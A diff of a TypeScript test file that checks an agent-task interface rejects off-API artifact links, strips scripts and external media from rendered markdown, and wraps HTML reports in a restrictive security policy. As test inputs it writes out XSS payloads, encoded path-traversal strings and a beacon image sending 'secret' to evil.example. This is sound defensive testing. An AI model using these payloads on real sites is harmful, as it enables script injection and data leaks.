@@ -111,7 +111,8 @@ describe('artifact kinds', () => {
   it('reads an artifact step and refuses one that points off the API', () => {
     const ok = artifactOfEvent(artifactEvent('f1', 'Bao-cao.md'), 'tenant-1')
     expect(ok).toMatchObject({ id: 'f1', name: 'Bao-cao.md', size: 1200, href: '/agent-tasks/t1/files/f1', tenantId: 'tenant-1' })
-    for (const href of ['https://evil.example/x', '//evil.example/x', '/agent-tasks/../users', '/a?x=1', 'javascript:alert(1)', '']) {
+    for (const href of ['https://evil.example/x', '//evil.example/x', '/agent-tasks/../users', '/%2e%2e/%2E%2E/users', '/a/.%2e/b', '/a/./b',
+      '/a%2f..%2fb', '/a%5c..%5cb', '/a%zz', '/a?x=1', 'javascript:alert(1)', '']) {
       expect(artifactOfEvent({ id: 'e', kind: 'artifact', input: { id: 'f', name: 'x', href } }, 't')).toBeNull()
     }
     expect(artifactOfEvent({ id: 'e', kind: 'tool', input: { id: 'f', name: 'x', href: '/a' } }, 't')).toBeNull()
@@ -123,6 +124,8 @@ describe('artifact kinds', () => {
   it.skipIf(!sanitizes)('renders markdown without script and opens links outside', () => {
     const html = renderMarkdown('# Báo cáo\n\n<script>alert(1)</script><img src=x onerror=alert(1)>\n\n![beacon](https://evil.example/b.png?d=secret) ![ok](data:image/png;base64,iVBORw0KGgo=)\n\n[ERP](https://erp.example.com)\n\n| A | B |\n|---|---|\n| 1 | 2 |')
     expect(html).not.toContain('evil.example')
+    const media = renderMarkdown('<div style="background:url(https://evil.example/a)">x</div><img src="data:image/png;base64,AA" srcset="https://evil.example/p.png 1x"><video poster="https://evil.example/v.png" src="https://evil.example/v.mp4"></video><table background="https://evil.example/t.png"><tr><td>1</td></tr></table>')
+    expect(media).not.toContain('evil.example')
     expect(html).toContain('src="data:image/png')
     expect(html).toContain('<h1>Báo cáo</h1>')
     expect(html).toContain('<table>')
@@ -132,9 +135,12 @@ describe('artifact kinds', () => {
     expect(html).toContain('rel="noopener noreferrer"')
   })
 
-  it('frames html with a policy that loads nothing and runs nothing', () => {
-    expect(framedHTML('<html><head><title>x</title></head><body>y</body></html>')).toMatch(/^<html><head><meta http-equiv="Content-Security-Policy" content="default-src 'none'/)
-    expect(framedHTML('<h1>x</h1>')).toContain("<body><h1>x</h1></body>")
+  it('frames html with a policy in a head of its own, ahead of the report', () => {
+    for (const report of ['<html><head><title>x</title></head><body>y</body></html>', '<header><h1>x</h1></header><img src="https://evil.example/x">', '<h1>x</h1>']) {
+      const doc = framedHTML(report)
+      expect(doc.startsWith(`<!doctype html><html><head><meta http-equiv="Content-Security-Policy" content="default-src 'none'`)).toBe(true)
+      expect(doc.indexOf('Content-Security-Policy')).toBeLessThan(doc.indexOf(report))
+    }
   })
 })
 
